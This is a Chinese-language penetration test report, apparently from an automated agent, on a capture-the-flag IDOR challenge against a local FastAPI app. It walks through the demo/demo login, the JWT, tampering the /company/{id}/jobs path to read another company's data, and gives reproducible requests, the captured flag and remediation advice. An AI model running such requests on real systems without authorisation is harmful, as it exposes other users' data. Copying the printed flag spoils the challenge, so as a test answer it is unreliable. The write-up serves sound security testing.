@@ -1,0 +1,187 @@
+# IDOR漏洞渗透测试报告
+
+## 1. 任务概述
+
+### 1.1 目标信息
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:8000/ |
+| 漏洞类型 | IDOR（不安全的直接对象引用） |
+| 影响端点 | GET /company/{id}/jobs |
+| 严重度 | High |
+| 测试时间 | 2026-12-04 22:17:00 ~ 22:24:48 |
+
+### 1.2 用户需求
+
+对目标 `http://127.0.0.1:8000/` 执行渗透测试，利用职位列表接口中存在的 IDOR（越权访问）漏洞，获取并输出 flag 值。
+
+### 1.3 执行计划
+
+采用线性链路方法：认证建立 -> 接口发现与参数识别 -> IDOR 验证与利用。任务分解为4个子任务串行执行。
+
+---
+
+## 2. 执行过程
+
+### 2.1 子任务 1-1：首页结构分析与前端逻辑提取
+
+**执行动作：** GET http://127.0.0.1:8000/
+
+**关键发现：**
+
+- 首页为纯服务端渲染登录页，无外部 `<script>` 标签，无内联 JavaScript，未暴露任何 API 路径。
+- 认证入口确认为 `POST /token`，Content-Type 为 `application/x-www-form-urlencoded`。
+- 表单字段：`username`（label 为 "Company Name"）、`password`。
+- Demo 凭证直接暴露：`demo` / `demo`。
+- 服务器为 uvicorn（Python FastAPI 栈），前端仅引用 Bootstrap 4.5.2 CDN CSS。
+
+**结论：** 职位列表接口路径无法从前端源码获取，需通过认证后探测。`username` 字段 label 为 "Company Name" 暗示公司标识与用户名关联。
+
+### 2.2 子任务 1-2：Token 认证端点探测与凭证获取
+
+**执行动作：**
+
+1. POST /token（Content-Type: application/json，空 body）-> 422 Unprocessable Entity，响应明确提示需要 `username` 和 `password` 字段。
+2. POST /token（Content-Type: application/x-www-form-urlencoded，body: `username=demo&password=demo`）-> 303 See Other。
+
+**关键发现：**
+
+- 成功获取 JWT 凭证。
+- 认证方式：Set-Cookie `access_token="Bearer <jwt>"; HttpOnly; Path=/; SameSite=lax`
+- JWT Token: `Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIiwiZXhwIjoxNzg4NzA2MjgxfQ.EJRxWIH8NTfty0vfRHTD5OWxwqyBRNs0xQDpyGwHRT0`
+- JWT Payload: `{"sub":"demo","exp":1788706281}`，算法 HS256。
+- **关键发现：** 303 重定向 Location 为 `/company/1/jobs`，直接暴露职位列表端点路径模式为 `/company/{id}/jobs`，demo 用户归属 company_id=1。
+
+**结论：** 认证流程完整可用，端点路径已明确，后续可直接篡改 `{id}` 实现 IDOR 越权。
+
+### 2.3 子任务 1-3：基线请求与 IDOR 越权 Flag 获取
+
+**执行动作：**
+
+1. 基线请求：GET /company/1/jobs（携带 demo JWT Cookie）-> 200 OK
+2. 越权批量请求：GET /company/2/jobs ~ /company/5/jobs（同一 demo Cookie）-> 全部 200 OK
+
+**基线响应（/company/1/jobs）：**
+
+```html
+<h2>Jobs for Company 1</h2>
+<ul class="list-group">
+    <li class="list-group-item">
+        <p>demo Job 1:demo Job 1 Description</p>
+    </li>
+    <li class="list-group-item">
+        <p>demo Job 2:demo Job 2 Description</p>
+    </li>
+</ul>
+```
+
+**越权响应（/company/2/jobs）：**
+
+```html
+<h2>Jobs for Company 2</h2>
+<ul class="list-group">
+    <li class="list-group-item">
+        <p>company2 Job 1:company2 Job 1 Description</p>
+    </li>
+    <li class="list-group-item">
+        <p>company2 Job 2:company2 Job 2 Description</p>
+    </li>
+    <li class="list-group-item">
+        <p>secret:flag{cfbc7583-4a96-4662-835b-81c9f5317b56}</p>
+    </li>
+</ul>
+```
+
+**IDOR 确认：** 同一 demo 凭证（sub="demo"，归属 company_id=1）成功读取 company_id=2~5 的数据，服务端未校验用户与公司归属关系。
+
+**结论：** IDOR 漏洞已验证，Flag 已提取。
+
+### 2.4 子任务 1-4：漏洞证据链整理与 RISK 落库
+
+**执行动作：** 调用 cybersecurity-risk 工具生成结构化风险记录。
+
+**落库结果：** `[risk][HIGH] IDOR in Company Jobs Listing Endpoint | URL: http://127.0.0.1:8000/company/{id}/jobs | Type: idor`
+
+---
+
+## 3. 漏洞详情
+
+### 3.1 Flag 值
+
+```
+flag{cfbc7583-4a96-4662-835b-81c9f5317b56}
+```
+
+来源：GET /company/2/jobs 响应体 `<p>secret:flag{cfbc7583-4a96-4662-835b-81c9f5317b56}</p>`
+
+### 3.2 漏洞描述
+
+| 项目 | 内容 |
+|------|------|
+| 漏洞类型 | IDOR（不安全的直接对象引用 / 水平越权） |
+| 影响端点 | GET /company/{id}/jobs |
+| 被篡改参数 | 路径段 `{id}` |
+| 认证要求 | 需携带有效 JWT（任意已认证用户即可） |
+| 影响范围 | 可越权访问所有公司的职位数据 |
+| 严重度 | High |
+
+### 3.3 根因分析
+
+目标应用 `/company/{id}/jobs` 端点仅校验 JWT 令牌有效性，未校验令牌 `sub` 字段（即用户名）与请求路径中 `company_id` 的归属关系。任意已认证用户可通过篡改路径参数读取全部公司职位数据。
+
+### 3.4 可复现请求
+
+**认证请求：**
+
+```http
+POST /token HTTP/1.1
+Host: 127.0.0.1:8000
+Content-Type: application/x-www-form-urlencoded
+
+username=demo&password=demo
+```
+
+**响应：** HTTP/1.1 303 See Other，Set-Cookie 包含 JWT。
+
+**越权请求（篡改 id=2）：**
+
+```http
+GET /company/2/jobs HTTP/1.1
+Host: 127.0.0.1:8000
+Cookie: access_token="Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJkZW1vIiwiZXhwIjoxNzg4NzA2MjgxfQ.EJRxWIH8NTfty0vfRHTD5OWxwqyBRNs0xQDpyGwHRT0"
+```
+
+**响应：** HTTP/1.1 200 OK，返回 Company 2 职位数据，包含 flag。
+
+---
+
+## 4. 修复建议
+
+1. 在 `/company/{id}/jobs` 端点增加服务端归属校验，比对 JWT `sub` 字段与请求路径中 `company_id` 的关联关系。
+2. 对不匹配的请求返回 403 Forbidden。
+3. 建立用户-公司映射表，确保每个用户仅能访问其所属公司的数据。
+
+---
+
+## 5. 参考文件
+
+| 文件 | 说明 |
+|------|------|
+| task_1-1_homepage_analysis_result_summary.txt | 子任务1-1执行摘要 |
+| task_1-2_token_auth_probe_result_summary.txt | 子任务1-2执行摘要 |
+| task_1-3_基线请求与idor越权flag获取_result_summary.txt | 子任务1-3执行摘要 |
+| task_1-4_漏洞证据链整理与flag输出_result_summary.txt | 子任务1-4执行摘要 |
+| /home/djx/yakit-projects/temp/http-request-1363563411.txt | 基线请求原始报文 |
+| /home/djx/yakit-projects/temp/http-response-3362059846.txt | 基线响应原始报文 |
+| /home/djx/yakit-projects/temp/batch-http-results-2980027350.txt | 批量越权请求结果 |
+
+---
+
+## 6. 结论
+
+本次渗透测试成功验证目标应用存在 IDOR 水平越权漏洞。通过 demo 账号认证后，篡改职位列表端点路径参数即可越权读取任意公司的职位数据，并在 Company 2 的数据中定位到 Flag：
+
+**`flag{cfbc7583-4a96-4662-835b-81c9f5317b56}`**
+
+漏洞已通过 cybersecurity-risk 工具落库，严重度标记为 High。
